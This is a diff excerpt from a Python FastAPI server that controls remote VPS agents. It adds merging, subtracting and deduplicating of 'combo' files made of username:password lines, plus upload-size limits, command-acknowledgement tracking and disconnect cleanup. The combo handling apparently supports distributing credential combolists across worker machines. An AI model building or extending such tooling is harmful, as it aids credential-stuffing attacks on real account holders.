+        def _line_key(ln: str) -> str:
+            if ":" in ln:
+                u, p = ln.split(":", 1)
+                return f"{u.strip().lower()}:{p.strip()}"
+            return ln.strip().lower()
+
+        def _combine() -> list[str]:
+            texts = [open(fp, "r", encoding="utf-8", errors="ignore").read() for _, fp in paths]
+            if mode == "subtract":
+                base = clean_combos(texts[0])
+                sub_keys = {_line_key(ln) for t in texts[1:] for ln in clean_combos(t)}
+                out = []
+                seen = set()
+                for ln in base:
+                    k = _line_key(ln)
+                    if k in sub_keys or (body.dedup and k in seen):
+                        continue
+                    seen.add(k)
+                    out.append(ln)
+                return out
+            merged: list[str] = []
+            seen: set[str] = set()
+            for t in texts:
+                for ln in clean_combos(t):
+                    k = _line_key(ln)
+                    if body.dedup and k in seen:
+                        continue
+                    seen.add(k)
+                    merged.append(ln)
+            return merged
+
+        result_lines = await asyncio.to_thread(_combine)
+        await asyncio.to_thread(_write_bytes_atomic, out_fp, ("\n".join(result_lines) + ("\n" if result_lines else "")).encode("utf-8"))
+        return {"ok": True, "filename": out_name, "lines": len(result_lines), "mode": mode}
+
     @app.get("/api/v1/agent/combo/{job_id}/{target_vps_id}")
     async def download_combo(job_id: str, target_vps_id: str, vps_id: str = Depends(require_agent_auth)):
         jid = _validate_safe_id(job_id, "job_id")
@@ -2606,22 +3643,32 @@ def create_app(
         if fut.done():
             return {"ok": True}
         ctype = (request.headers.get("content-type") or "").lower()
-        body = await request.body()
-        if len(body) > 20 * 1024 * 1024:
-            fut.set_exception(RuntimeError("Agent response exceeds 20MB limit"))
-            raise HTTPException(status_code=413, detail="File exceeds 20MB limit")
+        chunks: list[bytes] = []
+        total_rx = 0
+        async for chunk in request.stream():
+            total_rx += len(chunk)
+            if total_rx > 20 * 1024 * 1024:
+                if not fut.done():
+                    fut.set_exception(RuntimeError("Agent response exceeds 20MB limit"))
+                raise HTTPException(status_code=413, detail="File exceeds 20MB limit")
+            chunks.append(chunk)
+        body = b"".join(chunks)
+        if fut.done():
+            return {"ok": True}
         if "application/json" in ctype:
             err_msg = "file fetch failed"
             try:
                 err_msg = str(json.loads(body.decode("utf-8")).get("error") or err_msg)
             except Exception:
                 pass
-            if "not found" in err_msg.lower():
-                fut.set_exception(FileNotFoundError(err_msg))
-            else:
-                fut.set_exception(RuntimeError(err_msg))
+            if not fut.done():
+                if "not found" in err_msg.lower():
+                    fut.set_exception(FileNotFoundError(err_msg))
+                else:
+                    fut.set_exception(RuntimeError(err_msg))
             return {"ok": True}
-        fut.set_result(body)
+        if not fut.done():
+            fut.set_result(body)
         return {"ok": True}
 
     @app.get("/api/v1/vps/provision/{vps_id}/logs", dependencies=[Depends(require_ui_auth)])
@@ -2857,6 +3904,7 @@ def create_app(
         raw = await bundle.read()
         try:
             res = await restore_induk_bundle(raw, base_data, db)
+            await db.init()
         except ValueError as ve:
             raise HTTPException(status_code=400, detail=str(ve))
         await _broadcast_snapshot()
@@ -3020,6 +4068,9 @@ def create_app(
                     msg = str(data.get("message") or "")
                     await db.ack_command(vps_id, cmd_id, ok=ok, message=msg)
                     cmd_type = await db.get_command_type(vps_id, cmd_id)
+                    ack_entry = pending_cmd_acks.pop(cmd_id, None)
+                    if ack_entry is not None:
+                        ack_entry[1].set()
                     await db.touch_seen(vps_id)
                     await hub.broadcast_ui({"type": "cmd_ack", "vps_id": vps_id, "cmd_id": cmd_id, "cmd_type": cmd_type, "ok": ok, "message": msg})
                 elif mtype == "ping":
@@ -3030,9 +4081,14 @@ def create_app(
         finally:
             if hub.agent_sockets.get(vps_id) is ws:
                 hub.agent_sockets.pop(vps_id, None)
-            for rid, (exp_vid, fut) in list(pending_file_rpcs.items()):
-                if exp_vid == vps_id and not fut.done():
-                    fut.set_exception(RuntimeError("agent disconnected"))
+            if hub.agent_sockets.get(vps_id) is None:
+                for rid, (exp_vid, fut) in list(pending_file_rpcs.items()):
+                    if exp_vid == vps_id and not fut.done():
+                        fut.set_exception(RuntimeError("agent disconnected"))
+                for cid, (exp_vid, ev) in list(pending_cmd_acks.items()):
+                    if exp_vid == vps_id:
+                        pending_cmd_acks.pop(cid, None)
+                        ev.set()
             with contextlib.suppress(RuntimeError, Exception):
                 await _broadcast_snapshot()
 
